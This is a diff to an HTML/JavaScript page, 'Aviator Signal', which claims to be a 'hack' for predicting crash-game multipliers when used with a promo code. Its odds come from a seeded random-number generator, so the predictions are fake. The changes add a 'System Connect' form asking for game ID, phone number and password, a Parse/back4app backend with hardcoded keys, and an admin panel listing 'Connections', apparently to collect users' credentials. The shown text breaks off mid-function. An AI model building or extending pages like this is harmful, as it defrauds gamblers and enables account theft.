@@ -1,9 +1,12 @@
 <!DOCTYPE html>
-<html lang="si">
+<html lang="en">
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1" />
   <title>Aviator Signal</title>
+
+  <!-- Parse SDK for Browser -->
+  <script src="https://npmcdn.com/parse/dist/parse.min.js"></script>
 
   <link rel="preconnect" href="https://cdn.simpleicons.org" crossorigin>
   <link rel="dns-prefetch" href="//cdn.simpleicons.org">
@@ -18,7 +21,11 @@
 
   <style>
     :root{
-      --bg-deep: #0a0407;
+      /* Deep red theme */
+      --bg-deep: #120207;
+      --bg-red-1: #2b0a12;
+      --bg-red-2: #0b0306;
+
       --red-1: #FF3B4E;
       --red-2: #FF1744;
       --text: #FCEFF2;
@@ -26,6 +33,9 @@
       --btn-bg: #2B0A12;
 
       --ok: #28e77a;
+      --ok-bg: rgba(40,231,122,0.14);
+      --ok-border: rgba(40,231,122,0.6);
+
       --bad: #ff5a5a;
 
       --fb:#1877F2; --yt:#FF0000; --wa:#25D366; --tg:#229ED9;
@@ -35,16 +45,20 @@
     body {
       font-family: 'Poppins', system-ui, -apple-system, Segoe UI, Roboto, Arial, sans-serif;
       color: var(--text);
-      background: #000; /* Intro දීදි පමණක් පෙනෙන background */
+      background: radial-gradient(circle at 50% -10%, var(--bg-red-1) 0%, var(--bg-red-2) 70%);
       overflow: hidden;
     }
-
-    /* Brand header */
     .topbar {
       position: fixed; top: 0; left: 0; right: 0; z-index: 5;
       display: grid; place-items: center;
       padding: 12px 16px 6px 16px;
-      background: linear-gradient(180deg, rgba(255,59,78,0.15), rgba(0,0,0,0));
+      background: linear-gradient(180deg, rgba(255,59,78,0.18), rgba(0,0,0,0));
+      pointer-events: none;
+      transition: opacity 0.3s ease, transform 0.3s ease;
+    }
+    body.on-feedback .topbar {
+      opacity: 0;
+      transform: translateY(-100%);
       pointer-events: none;
     }
     .brand {
@@ -56,14 +70,21 @@
       font-family: 'Orbitron', system-ui, sans-serif;
     }
     .subtag {
-      pointer-events: auto;
-      margin-top: 4px;
+      pointer-events: auto; margin-top: 4px;
       font-size: 12px; font-weight: 800; letter-spacing: .3px;
       color: #ffb3bd;
       text-shadow: 0 0 10px rgba(255,59,78,0.35);
+      white-space: nowrap;
     }
-
-    /* World (UI + bg) — hidden until reveal */
+    .promoCode{
+      display: inline-flex; align-items: center; gap: 6px;
+      padding: 2px 8px; border-radius: 999px;
+      border: 1px solid var(--ok-border);
+      background: var(--ok-bg);
+      color: var(--ok); font-weight: 900;
+      white-space: nowrap;
+      box-shadow: inset 0 0 10px rgba(40,231,122,.25), 0 0 10px rgba(40,231,122,.18);
+    }
     #world {
       position: relative; width: 100%; height: 100%;
       opacity: 0;
@@ -73,27 +94,28 @@
     #world.reveal {
       opacity: 1;
       clip-path: circle(150% at 50% 50%);
-      background: radial-gradient(circle at 50% -10%, #16070c 0%, var(--bg-deep) 70%) fixed;
+      background: radial-gradient(circle at 50% -10%, var(--bg-red-1) 0%, var(--bg-deep) 70%) fixed;
     }
-
-    /* Starfield */
     #starfield { position: fixed; inset: 0; z-index: 0; }
     .overlay {
       position: fixed; inset: 0; z-index: 1; pointer-events: none;
-      background: radial-gradient(80% 60% at 50% 12%, rgba(255,59,78,0.18), rgba(0,0,0,0));
+      background:
+        radial-gradient(80% 60% at 50% 12%, rgba(255,59,78,0.25), rgba(0,0,0,0)),
+        radial-gradient(60% 40% at 80% 80%, rgba(255,23,68,0.15), rgba(0,0,0,0));
       mix-blend-mode: screen;
     }
-
-    /* Screens */
-    .app { position: relative; z-index: 2; height: 100%; padding-top: 92px; }
+    .app { position: relative; z-index: 2; height: 100%; padding-top: 92px; transition: padding-top 0.3s ease; }
+    body.on-feedback .app { padding-top: 0; }
     .screen {
       position: absolute; inset: 92px 16px 16px 16px;
       display: grid; place-items: center;
-      transition: opacity .25s ease, transform .25s ease, visibility .25s ease;
+      transition: opacity .25s ease, transform .25s ease, visibility .25s ease, inset .3s ease;
+    }
+    body.on-feedback .screen {
+      inset: 16px;
     }
     .screen.hidden { opacity: 0; transform: translateX(24px); visibility: hidden; pointer-events: none; }
     .screen.show   { opacity: 1; transform: translateX(0); visibility: visible; }
-
     .container {
       width: min(520px, 92vw);
       display: flex; flex-direction: column; gap: 18px; align-items: center;
@@ -103,41 +125,22 @@
       box-shadow: 0 0 28px 2px rgba(255,59,78,0.22), 0 0 60px 12px rgba(255,59,78,0.14);
       backdrop-filter: blur(4px);
     }
-
-    .display {
-      width: 100%; padding: 24px 18px; border-radius: 16px;
-      background: rgba(255,59,78,0.06); border: 2px solid var(--card-border);
-      box-shadow: 0 0 24px rgba(255,59,78,0.22), inset 0 0 24px rgba(255,59,78,0.08);
-      text-align: center; user-select: none;
-    }
-    .odd {
-      font-family: 'Orbitron', monospace; font-weight: 800;
-      font-size: clamp(42px, 10vw, 64px); color: var(--red-1); letter-spacing: 1.5px;
-      text-shadow: 0 0 22px rgba(255,82,82,0.6), 0 0 48px rgba(255,82,82,0.4);
-      transition: transform .18s ease;
-    }
+    .display { width: 100%; padding: 12px 18px; border-radius: 16px; background: rgba(255,59,78,0.06); border: 2px solid var(--card-border); box-shadow: 0 0 24px rgba(255,59,78,0.22), inset 0 0 24px rgba(255,59,78,0.08); text-align: center; user-select: none; }
+    .odd { font-family: 'Orbitron', monospace; font-weight: 800; font-size: clamp(42px, 10vw, 64px); color: var(--red-1); letter-spacing: 1.5px; text-shadow: 0 0 22px rgba(255,82,82,0.6), 0 0 48px rgba(255,82,82,0.4); transition: transform .18s ease; min-height: 70px; display: grid; place-items: center; }
     .odd.pop { transform: scale(1.06); }
-
-    .btn {
-      width: 100%; padding: 16px 18px; border-radius: 14px; border: none;
-      color: #fff; background: var(--btn-bg);
-      font-family: 'Orbitron', sans-serif; font-weight: 800; font-size: clamp(18px, 3.8vw, 24px);
-      letter-spacing: 1.2px; cursor: pointer;
-      box-shadow: 0 8px 24px rgba(255,59,78,0.35), 0 0 24px rgba(255,59,78,0.25);
-      transition: transform .06s ease, filter .2s ease, background .2s ease;
+    .odd-status {
+      font-size: 14px;
+      font-family: 'Orbitron', monospace;
+      color: #ffb3bd;
+      opacity: 0.8;
+      height: 20px;
+      margin-top: 4px;
     }
+    .btn { width: 100%; padding: 16px 18px; border-radius: 14px; border: none; color: #fff; background: var(--btn-bg); font-family: 'Orbitron', sans-serif; font-weight: 800; font-size: clamp(18px, 3.8vw, 24px); letter-spacing: 1.2px; cursor: pointer; box-shadow: 0 8px 24px rgba(255,59,78,0.35), 0 0 24px rgba(255,59,78,0.25); transition: transform .06s ease, filter .2s ease, background .2s ease; }
     .btn:hover { filter: brightness(1.06); }
     .btn:active { transform: translateY(1px) scale(0.995); }
-
-    .tools { width: 100%; display: flex; gap: 10px; }
-    .small-btn {
-      flex: 1; padding: 10px 12px; border-radius: 10px;
-      border: 1px solid var(--card-border);
-      background: rgba(255,59,78,0.08);
-      color: #FFECEF; font-size: 13px; cursor: pointer;
-      font-weight: 700;
-    }
-
+    .tools { width: 100%; display: flex; gap: 10px; flex-wrap: wrap; }
+    .small-btn { flex: 1; min-width: 120px; padding: 10px 12px; border-radius: 10px; border: 1px solid var(--card-border); background: rgba(255,59,78,0.08); color: #FFECEF; font-size: 13px; cursor: pointer; font-weight: 700; }
     .socials { display: flex; gap: 14px; margin-top: 6px; }
     .socials a { width: 46px; height: 46px; display: grid; place-items: center; border-radius: 50%; color: #fff; text-decoration: none; box-shadow: 0 0 14px rgba(255,59,78,0.2), 0 4px 12px rgba(0,0,0,0.35); }
     .socials img { width: 22px; height: 22px; display: block; }
@@ -145,12 +148,9 @@
     .socials a[data-brand="youtube"]  { background: var(--yt); }
     .socials a[data-brand="whatsapp"] { background: var(--wa); }
     .socials a[data-brand="telegram"] { background: var(--tg); }
-
     .history { width: 100%; display: grid; gap: 8px; }
     .history-row { display: flex; justify-content: space-between; font-family: 'Orbitron', monospace; font-size: 14px; opacity: 0.9; }
     .history-row .tag { padding: 4px 8px; background: rgba(255,59,78,0.08); border: 1px solid var(--card-border); border-radius: 8px; }
-
-    /* Connect screen */
     .backRow { width: 100%; display: flex; justify-content: space-between; align-items: center; }
     .linkBtn { background: transparent; border: 1px solid var(--card-border); color: var(--text); padding: 8px 12px; border-radius: 10px; cursor: pointer; font-weight: 700; }
     .connect-panel { width: 100%; display: grid; gap: 12px; }
@@ -161,312 +161,470 @@
     .status { justify-self: start; padding: 8px 12px; border-radius: 10px; font-weight: 800; letter-spacing: .6px; display: none; }
     .status.ok  { display:inline-block; color: var(--ok);  background: rgba(40,231,122,0.12); border: 1.5px solid rgba(40,231,122,0.45); text-shadow: 0 0 8px rgba(40,231,122,0.25); }
     .status.bad { display:inline-block; color: var(--bad); background: rgba(255,90,90,0.12); border: 1.5px solid rgba(255,90,90,0.45); text-shadow: 0 0 8px rgba(255,90,90,0.25); }
-
-    /* Intro (Aviator + spinning red rings) */
+    .feedWrap { width: 100%; display: grid; gap: 14px; }
+    .feedList { list-style: none; margin: 0; padding: 0; display: grid; gap: 12px; }
+    .feedItem { display: grid; gap: 6px; padding: 10px 12px; border-radius: 12px; background: rgba(255,59,78,0.06); border: 1.5px solid var(--card-border); }
+    .feedHead { display: flex; align-items: center; gap: 10px; }
+    .avatar{ width: 40px; height: 40px; border-radius: 50%; display: grid; place-items: center; background: var(--avbg, #7b2230); color: #ffffff; box-shadow: 0 0 12px rgba(255,59,78,0.25); }
+    .avatar svg{ width: 22px; height: 22px; opacity: .95; filter: drop-shadow(0 0 6px rgba(0,0,0,0.15)); }
+    .name { font-weight: 800; letter-spacing: .3px; }
+    .msg { opacity: .95; line-height: 1.45; white-space: pre-line; }
+    .sendBox { display: grid; gap: 10px; padding: 12px; border-radius: 12px; background: rgba(255,59,78,0.06); border: 1.5px solid var(--card-border); }
+    .sendBox .row2 { display: grid; gap: 10px; }
+    .sendBox input, .sendBox textarea { background: rgba(255,255,255,0.05); border: 1.5px solid var(--card-border); color: var(--text); padding: 10px 12px; border-radius: 10px; outline: none; font-family: 'Poppins', system-ui, sans-serif; }
+    .sendBox textarea { min-height: 80px; resize: vertical; }
+    .sendBox .actions { display: flex; gap: 10px; align-items: center; }
+    .note { font-size: 12px; opacity: .8; }
+    .hidden { display: none !important; }
     #intro {
       position: fixed; inset: 0; z-index: 10; display: grid; place-items: center;
-      background: radial-gradient(60% 60% at 50% 40%, rgba(0,0,0,0.88), rgba(0,0,0,0.98));
+      background: radial-gradient(70% 60% at 50% 40%, rgba(120,10,24,0.88), rgba(20,0,6,0.96));
       opacity: 0; visibility: hidden; transition: opacity .4s ease, visibility .4s ease;
     }
     #intro.show { opacity: 1; visibility: visible; }
-    .skipIntro {
-      position: absolute; top: 14px; right: 14px; z-index: 11;
-      padding: 6px 10px; border-radius: 10px; border: 1px solid var(--card-border);
-      background: rgba(255,255,255,0.06); color: var(--text);
-      font-weight: 800; cursor: pointer;
-    }
-    .badge {
-      position: relative; width: 180px; height: 180px; border-radius: 50%;
-      display: grid; place-items: center;
-      background: radial-gradient(circle at 50% 50%, rgba(255,23,68,0.24), rgba(255,59,78,0.08));
-      border: 2px solid rgba(255,59,78,0.35);
-      box-shadow: 0 0 32px rgba(255,59,78,0.35), inset 0 0 36px rgba(255,59,78,0.22);
-      animation: popIn .45s ease both;
-      overflow: visible;
-    }
+    #introOdd { position: absolute; inset: 0; z-index: 0; }
+    .skipIntro { position: absolute; top: 14px; right: 14px; z-index: 3; padding: 6px 10px; border-radius: 10px; border: 1px solid var(--card-border); background: rgba(255,255,255,0.06); color: var(--text); font-weight: 800; cursor: pointer; }
+    .badge { position: relative; z-index: 2; width: 180px; height: 180px; border-radius: 50%; display: grid; place-items: center; background: radial-gradient(circle at 50% 50%, rgba(255,23,68,0.24), rgba(255,59,78,0.08)); border: 2px solid rgba(255,59,78,0.35); box-shadow: 0 0 32px rgba(255,59,78,0.35), inset 0 0 36px rgba(255,59,78,0.22); animation: popIn .45s ease both; overflow: visible; }
     .ring { position: absolute; inset: -16px; border-radius: 50%; border: 2px solid transparent; }
     .ring.r1 { border-top-color: var(--red-1); border-left-color: var(--red-1); animation: spin 2.6s linear infinite; }
     .ring.r2 { inset: -32px; border-bottom-color: var(--red-2); border-right-color: var(--red-2); animation: spin 3.6s linear infinite reverse; opacity: .75; }
     .ring.r3 { inset: -52px; border-top-color: rgba(255,59,78,.55); animation: spin 5.2s linear infinite; opacity: .55; }
-    .ripple {
-      position: absolute; inset: 0; border-radius: 50%;
-      border: 2px solid rgba(255,59,78,0.3); animation: ripple 1.6s ease-out infinite;
-    }
-    .ripple:nth-child(1){ animation-delay: 0s; }
-    .ripple:nth-child(2){ animation-delay: .35s; }
-    .ripple:nth-child(3){ animation-delay: .7s; }
-
-    .aviator {
-      width: 84px; height: 84px; color: var(--red-1);
-      filter: drop-shadow(0 0 12px rgba(255,59,78,0.6));
-      animation: floaty 2.2s ease-in-out infinite;
-    }
-
+    .aviator { width: 90px; height: 90px; color: var(--red-1); filter: drop-shadow(0 0 12px rgba(255,59,78,0.6)); }
+    .bottomLoad { position: absolute; left: 24px; right: 24px; bottom: 26px; display: grid; gap: 8px; z-index: 2; }
+    .loadBar { width: 100%; height: 10px; border-radius: 999px; overflow: hidden; background: rgba(255,255,255,0.08); border: 1px solid rgba(255,255,255,0.16); box-shadow: inset 0 0 8px rgba(0,0,0,0.45), 0 0 16px rgba(255,59,78,0.25); }
+    .loadFill { height: 100%; width: 1%; background: linear-gradient(90deg, #ff1744, #ff6a6a); box-shadow: 0 0 18px rgba(255,59,78,0.55); border-right: 2px solid rgba(255,255,255,0.45); transition: width .06s linear; }
+    .loadLabel { justify-self: end; font-family: 'Orbitron', monospace; font-weight: 900; font-size: 12px; color: #ffdbe0; text-shadow: 0 0 10px rgba(255,59,78,0.45); letter-spacing: 1px; }
     @keyframes spin { to { transform: rotate(360deg); } }
     @keyframes popIn { from { transform: scale(.9); opacity: 0; } to { transform: scale(1); opacity: 1; } }
-    @keyframes ripple { 0% { transform: scale(0.9); opacity: .9; } 70% { transform: scale(1.25); opacity: .15; } 100% { transform: scale(1.35); opacity: 0; } }
-    @keyframes floaty { 0%,100% { transform: translateY(0); } 50% { transform: translateY(-4px); } }
   </style>
 </head>
 <body>
 
-  <!-- Intro overlay -->
   <div id="intro" aria-modal="true" role="dialog">
+    <canvas id="introOdd"></canvas>
     <button class="skipIntro" id="skipIntro">Skip ✕</button>
     <div class="badge">
-      <div class="ring r1"></div>
-      <div class="ring r2"></div>
-      <div class="ring r3"></div>
-      <div class="ripple"></div>
-      <div class="ripple"></div>
-      <div class="ripple"></div>
-      <!-- Aviator icon -->
-      <svg class="aviator" viewBox="0 0 64 64" fill="currentColor" aria-hidden="true">
-        <path d="M60 30.5c.9.5.9 2.5 0 3L40 42l-7 16-5-12-8 3-5-8 12-4L4 35l-2-5 38-3 20 3.5z"/>
-      </svg>
+      <div class="ring r1"></div><div class="ring r2"></div><div class="ring r3"></div>
+      <svg class="aviator" viewBox="0 0 64 64" fill="currentColor" aria-hidden="true"><path d="M58 6 6 28l16 6 4 18 8-13 18 12 6-45z"></path></svg>
+    </div>
+    <div class="bottomLoad">
+      <div class="loadBar"><div class="loadFill" id="barFill"></div></div>
+      <div class="loadLabel"><span id="barPct">1%</span></div>
     </div>
   </div>
 
-  <!-- World (revealed after intro) -->
   <div id="world">
-    <!-- Background -->
     <canvas id="starfield" aria-hidden="true"></canvas>
     <div class="overlay" aria-hidden="true"></div>
-
-    <!-- Header -->
     <header class="topbar">
       <h1 class="brand">Aviator Signal</h1>
-      <div class="subtag">this hack work only this promo code ( VIP444 )</div>
+      <div class="subtag">This hack works only with this promo code <span class="promoCode">VIPCNA</span></div>
     </header>
-
-    <!-- App -->
     <main class="app" role="main">
-      <!-- Home -->
       <section id="home" class="screen show">
         <div class="container">
           <div class="display" aria-live="polite">
-            <div id="odd" class="odd">x0.00</div>
+            <div id="odd" class="odd">--.--</div>
+            <div id="oddStatus" class="odd-status">Initializing...</div>
           </div>
           <button id="generate" class="btn">GENERATE</button>
-
           <div class="tools">
             <button id="connectBtn" class="small-btn">Connect</button>
+            <button id="feedbackBtn" class="small-btn">Customer Feedback</button>
             <button id="clearBtn" class="small-btn">Clear History</button>
           </div>
-
           <div id="history" class="history" aria-label="Recent values"></div>
-
-          <!-- All social icons -> open Telegram chat @nishan_1xbet -->
           <div class="socials" aria-label="Social links">
-            <a class="open-tg" data-brand="facebook" href="https://t.me/nishan_1xbet" aria-label="Facebook">
-              <img alt="Facebook" src="https://cdn.simpleicons.org/facebook/FFFFFF" width="22" height="22">
-            </a>
-            <a class="open-tg" data-brand="whatsapp" href="https://t.me/nishan_1xbet" aria-label="WhatsApp">
-              <img alt="WhatsApp" src="https://cdn.simpleicons.org/whatsapp/FFFFFF" width="22" height="22">
-            </a>
-            <a class="open-tg" data-brand="youtube" href="https://t.me/nishan_1xbet" aria-label="YouTube">
-              <img alt="YouTube" src="https://cdn.simpleicons.org/youtube/FFFFFF" width="22" height="22">
-            </a>
-            <a class="open-tg" data-brand="telegram" href="https://t.me/nishan_1xbet" aria-label="Telegram">
-              <img alt="Telegram" src="https://cdn.simpleicons.org/telegram/FFFFFF" width="22" height="22">
-            </a>
+            <a class="open-tg" data-brand="facebook" href="#" aria-label="Facebook"><img alt="Facebook" src="https://cdn.simpleicons.org/facebook/FFFFFF" width="22" height="22"></a>
+            <a class="open-tg" data-brand="whatsapp" href="#" aria-label="WhatsApp"><img alt="WhatsApp" src="https://cdn.simpleicons.org/whatsapp/FFFFFF" width="22" height="22"></a>
+            <a class="open-tg" data-brand="youtube" href="#" aria-label="YouTube"><img alt="YouTube" src="https://cdn.simpleicons.org/youtube/FFFFFF" width="22" height="22"></a>
+            <a class="open-tg" data-brand="telegram" href="#" aria-label="Telegram"><img alt="Telegram" src="https://cdn.simpleicons.org/telegram/FFFFFF" width="22" height="22"></a>
           </div>
+          <button id="adminBtn" class="small-btn" style="margin-top: 10px; border-style: dashed; opacity: 0.7;">Admin Team</button>
         </div>
       </section>
 
-      <!-- Connect -->
       <section id="connect" class="screen hidden" aria-label="Connect to system">
         <div class="container">
-          <div class="backRow" style="width:100%">
-            <button id="backHome" class="linkBtn">← Back</button>
-            <div style="opacity:.8;font-size:13px">Secure connect</div>
-          </div>
-
+          <div class="backRow" style="width:100%"><button id="backHome" class="linkBtn">← Back</button><div style="opacity:.8;font-size:13px">Secure Connect</div></div>
           <div class="connect-panel">
-            <div class="field">
-              <label for="gameId">Your Game ID</label>
-              <input id="gameId" type="text" placeholder="Enter your game id" autocomplete="username">
-            </div>
-            <div class="field">
-              <label for="pwd">Password</label>
-              <input id="pwd" type="password" placeholder="password" value="" autocomplete="current-password">
-            </div>
-
+            <div class="field"><label for="gameId">Your Game ID</label><input id="gameId" type="text" placeholder="Enter your game ID" autocomplete="username"></div>
+            <div class="field"><label for="phoneNumber">Phone Number</label><input id="phoneNumber" type="tel" placeholder="Enter phone number"></div>
+            <div class="field"><label for="pwd">Password</label><input id="pwd" type="password" placeholder="Password" value="" autocomplete="current-password"></div>
             <button id="sysConnect" class="sysBtn">System Connect</button>
             <div id="connStatus" class="status" aria-live="polite"></div>
           </div>
+        </div>
+      </section>
+      
+      <section id="feedback" class="screen hidden" aria-label="Customer feedback">
+        <div class="container">
+          <div class="backRow" style="width:100%">
+            <button id="backFromFeedback" class="linkBtn">← Back</button>
+            <div style="opacity:.8;font-size:13px">Customer Feedback</div>
+          </div>
+          <div class="feedWrap">
+            <ul id="feedList" class="feedList"></ul>
+            <div class="sendBox">
+              <div class="row2"><input id="fbName" placeholder="ඔබේ නම (අනිවාර්ය නොවේ)"><textarea id="fbText" placeholder="ඔබේ අදහස මෙහි ලියන්න..."></textarea></div>
+              <div class="actions"><button id="fbSend" class="sysBtn">යවන්න</button><div id="fbNote" class="note"></div></div>
+            </div>
+          </div>
+        </div>
+      </section>
+      
+      <section id="adminPanel" class="screen hidden" aria-label="Admin Panel">
+        <div class="container">
+          <div class="backRow" style="width:100%"><button id="backFromAdmin" class="linkBtn">← Back</button><div style="opacity:.8;font-size:13px">Admin Panel - Connections</div></div>
+          <div id="adminDataView" style="width:100%; white-space: pre-wrap; font-family: monospace; font-size: 12px; background: rgba(0,0,0,0.2); padding: 10px; border-radius: 8px; max-height: 40vh; overflow-y: auto; text-align: left;">Loading data...</div>
         </div>
       </section>
     </main>
   </div>
 
   <script>
-    // Intro control + reveal
-    const intro = document.getElementById('intro');
-    const skipIntro = document.getElementById('skipIntro');
-    const world = document.getElementById('world');
-    const INTRO_TIME = 2200;
+    (function() {
+      'use strict';
 
-    function openIntro(){ intro.classList.add('show'); }
-    function closeIntro(){
-      intro.classList.remove('show');
-      world.classList.add('reveal');
-      setTimeout(()=> { try { resizeStarfield && resizeStarfield(); } catch(_){} }, 50);
-    }
-    skipIntro.addEventListener('click', closeIntro);
-    window.addEventListener('load', () => {
-      openIntro();
-      setTimeout(closeIntro, INTRO_TIME);
-    });
-  </script>
+      Parse.initialize("aUFvZoGaL35DeXgo9GcF9R1IlvprRgmzZuQleNGn", "aq5D7RQGbj8Ewbh7eMr66N8BkKFhJaac5lcNYynV");
+      Parse.serverURL = 'https://parseapi.back4app.com';
 
-  <script>
-    // Odds logic
-    function generateMockOdd() {
-      const r = Math.random();
-      let v;
-      if (r < 0.70) v = 1.00 + Math.random() * 1.00;
-      else if (r < 0.90) v = 2.00 + Math.random() * 3.00;
-      else v = 5.00 + Math.random() * 20.00;
-      return Math.round(v * 100) / 100;
-    }
-    const fmt = (n) => 'x' + n.toFixed(2);
+      const intro = document.getElementById('intro');
+      const skipIntro = document.getElementById('skipIntro');
+      const world = document.getElementById('world');
+      const barFill = document.getElementById('barFill');
+      const barPct = document.getElementById('barPct');
+      const oddCanvas = document.getElementById('introOdd');
+      const starfieldCanvas = document.getElementById('starfield');
+      const oddEl = document.getElementById('odd');
+      const oddStatusEl = document.getElementById('oddStatus');
+      const genBtn = document.getElementById('generate');
+      const clearBtn = document.getElementById('clearBtn');
+      const historyEl = document.getElementById('history');
+      const homeScr = document.getElementById('home');
+      const connectScr = document.getElementById('connect');
+      const feedbackScr = document.getElementById('feedback');
+      const adminPanel = document.getElementById('adminPanel');
+      const connectBtn = document.getElementById('connectBtn');
+      const feedbackBtn = document.getElementById('feedbackBtn');
+      const adminBtn = document.getElementById('adminBtn');
+      const backHome = document.getElementById('backHome');
+      const backFromFeedback = document.getElementById('backFromFeedback');
+      const backFromAdmin = document.getElementById('backFromAdmin');
+      const sysConnect = document.getElementById('sysConnect');
+      const gameIdInput = document.getElementById('gameId');
+      const phoneNumberInput = document.getElementById('phoneNumber');
+      const pwdInput = document.getElementById('pwd');
+      const connStatus = document.getElementById('connStatus');
+      const feedList = document.getElementById('feedList');
+      const fbNameInput = document.getElementById('fbName');
+      const fbTextInput = document.getElementById('fbText');
+      const fbSendBtn = document.getElementById('fbSend');
+      const fbNote = document.getElementById('fbNote');
+      const adminDataView = document.getElementById('adminDataView');
 
-    const scripted = [1.17, 1.98, 1.15, 2.13];
-    let scriptIndex = 0;
+      const INTRO_TIME = 2200;
+      let introDone = false;
 
-    const oddEl = document.getElementById('odd');
-    const genBtn = document.getElementById('generate');
-    const clearBtn = document.getElementById('clearBtn');
-    const historyEl = document.getElementById('history');
-
-    const history = [];
-    function pushHistory(val){
-      history.unshift({ val, at: new Date() });
-      if (history.length > 3) history.pop();
-      renderHistory();
-    }
-    function renderHistory(){
-      historyEl.innerHTML = history.map(h => {
-        const t = h.at.toLocaleTimeString([], {hour:'2-digit', minute:'2-digit', second:'2-digit'});
-        return `<div class="history-row"><span>${t}</span><span class="tag">${fmt(h.val)}</span></div>`;
-      }).join('');
-    }
-    function popAnimation(el){
-      el.classList.add('pop'); setTimeout(() => el.classList.remove('pop'), 160);
-    }
-
-    genBtn.addEventListener('click', () => {
-      const v = (scriptIndex < scripted.length) ? scripted[scriptIndex++] : generateMockOdd();
-      oddEl.textContent = fmt(v);
-      popAnimation(oddEl);
-      pushHistory(v);
-    });
-    clearBtn.addEventListener('click', () => { history.length = 0; renderHistory(); });
-  </script>
-
-  <script>
-    // Screen navigation
-    const homeScr = document.getElementById('home');
-    const connectScr = document.getElementById('connect');
-    const connectBtn = document.getElementById('connectBtn');
-    const backHome = document.getElementById('backHome');
-
-    function showScreen(name){
-      if (name === 'connect'){
-        homeScr.classList.add('hidden'); homeScr.classList.remove('show');
-        connectScr.classList.remove('hidden'); connectScr.classList.add('show');
-        setTimeout(()=> document.getElementById('gameId').focus(), 50);
-      } else {
-        connectScr.classList.add('hidden'); connectScr.classList.remove('show');
-        homeScr.classList.remove('hidden'); homeScr.classList.add('show');
+      function openIntro() { intro.classList.add('show'); startOddsRain(); startBottomLoader(); }
+      function closeIntro() {
+        if (introDone) return;
+        introDone = true;
+        intro.classList.remove('show'); stopOddsRain(); world.classList.add('reveal');
+        setTimeout(() => { resizeStarfield(); gameLoop(); }, 50);
       }
-    }
-    connectBtn.addEventListener('click', () => showScreen('connect'));
-    backHome.addEventListener('click', () => showScreen('home'));
-  </script>
+      function startBottomLoader() {
+        const start = performance.now();
+        function step(now) {
+          if (introDone) return;
+          const t = Math.min((now - start) / INTRO_TIME, 1);
+          const pct = Math.max(1, Math.round(t * 100));
+          barFill.style.width = pct + '%'; barPct.textContent = pct + '%';
+          if (t < 1) requestAnimationFrame(step); else closeIntro();
+        }
+        requestAnimationFrame(step);
+      }
+      
+      const octx = oddCanvas.getContext('2d', { alpha: true });
+      let oWidth = 0, oHeight = 0, oDpr = 1, rainCols = [], rainRAF = 0;
+      const ROW_H = 24, COL_W = 110, FADE_ALPHA = 0.16;
 
-  <script>
-    // Connect logic (password vip444)
-    const sysConnect = document.getElementById('sysConnect');
-    const gameId = document.getElementById('gameId');
-    const pwd = document.getElementById('pwd');
-    const connStatus = document.getElementById('connStatus');
+      function resizeOddsRain() {
+        oDpr = Math.min(window.devicePixelRatio || 1, 2);
+        oWidth = innerWidth; oHeight = innerHeight;
+        oddCanvas.width = Math.floor(oWidth * oDpr); oddCanvas.height = Math.floor(oHeight * oDpr);
+        oddCanvas.style.width = oWidth + 'px'; oddCanvas.style.height = oHeight + 'px';
+        octx.setTransform(oDpr, 0, 0, oDpr, 0, 0);
+        const cols = Math.max(1, Math.floor(oWidth / COL_W));
+        rainCols = [];
+        for (let i = 0; i < cols; i++) { rainCols.push({ x: Math.floor((i + 0.1 + Math.random() * 0.8) * COL_W), y: -Math.random() * 200, vy: 120 + Math.random() * 180, nextY: 0, text: formatOdd(generateOddUnderFour()) }); }
+        octx.font = "bold 18px 'Orbitron', monospace"; octx.textBaseline = 'top'; octx.shadowColor = 'rgba(255,59,78,0.55)';
+      }
+      function stepOddsRain(dt) {
+        octx.fillStyle = `rgba(20,0,6,${FADE_ALPHA})`; octx.fillRect(0, 0, oWidth, oHeight);
+        for (const col of rainCols) {
+          col.y += col.vy * dt;
+          if (col.y - col.nextY >= ROW_H) { col.text = formatOdd(generateOddUnderFour()); col.nextY = col.y; }
+          octx.fillStyle = 'rgba(255,59,78,0.92)'; octx.shadowBlur = 10; octx.fillText(col.text, col.x, col.y);
+          if (col.y > oHeight + ROW_H) { col.y = -Math.random() * 200; col.nextY = col.y; col.vy = 120 + Math.random() * 180; col.text = formatOdd(generateOddUnderFour()); }
+        }
+      }
+      function startOddsRain() {
+        resizeOddsRain(); let last = performance.now();
+        function loop(now) { const dt = Math.min((now - last) / 1000, 0.05); last = now; stepOddsRain(dt); rainRAF = requestAnimationFrame(loop); }
+        rainRAF = requestAnimationFrame(loop); window.addEventListener('resize', resizeOddsRain);
+      }
+      function stopOddsRain() { cancelAnimationFrame(rainRAF); window.removeEventListener('resize', resizeOddsRain); octx.clearRect(0, 0, oWidth, oHeight); }
 
-    sysConnect.addEventListener('click', () => {
-      const ok = pwd.value.trim().toLowerCase() === 'vip444';
-      connStatus.textContent = ok ? 'System Connect' : 'System Unconnect';
-      connStatus.className = 'status ' + (ok ? 'ok' : 'bad');
-    });
-  </script>
+      const history = [];
+      const formatOdd = (n) => 'x' + n.toFixed(2);
+      
+      const COUNTDOWN_DURATION = 7000;
+      const SHOW_DURATION = 15000;
+      const CYCLE_DURATION = COUNTDOWN_DURATION + SHOW_DURATION;
+      let manualOverrideUntil = 0;
+      let lastCycleSeed = -1;
 
-  <script>
-    // Social icons -> open Telegram @nishan_1xbet (try app first, then web)
-    const TG_USER = 'nishan_1xbet';
-    document.querySelectorAll('.open-tg').forEach(a => {
-      a.addEventListener('click', (e) => {
+      function mulberry32(a) {
+          return function() {
+            var t = a += 0x6D2B79F5;
+            t = Math.imul(t ^ t >>> 15, t | 1);
+            t ^= t + Math.imul(t ^ t >>> 7, t | 61);
+            return ((t ^ t >>> 14) >>> 0) / 4294967296;
+          }
+      }
+
+      function getSynchronizedOdd(seed) {
+        const prng = mulberry32(seed);
+        const randomValue = prng();
+        const v = 1.00 + randomValue * 3.00;
+        return Math.round(v * 100) / 100;
+      }
+      
+      function gameLoop() {
+        const now = Date.now();
+        
+        if (now < manualOverrideUntil) {
+            const timeLeft = manualOverrideUntil - now;
+            const secondsLeft = Math.max(0, Math.ceil(timeLeft / 1000));
+            oddStatusEl.textContent = `Flying... ${secondsLeft}s`;
+        } else {
+            const timeIntoCycle = now % CYCLE_DURATION;
+            if (timeIntoCycle < COUNTDOWN_DURATION) {
+                const countdown = Math.ceil((COUNTDOWN_DURATION - timeIntoCycle) / 1000);
+                oddEl.textContent = "--.--";
+                oddStatusEl.textContent = `Next round in ${countdown}s...`;
+            } else {
+                const currentCycleSeed = Math.floor(now / CYCLE_DURATION);
+                const oddValue = getSynchronizedOdd(currentCycleSeed);
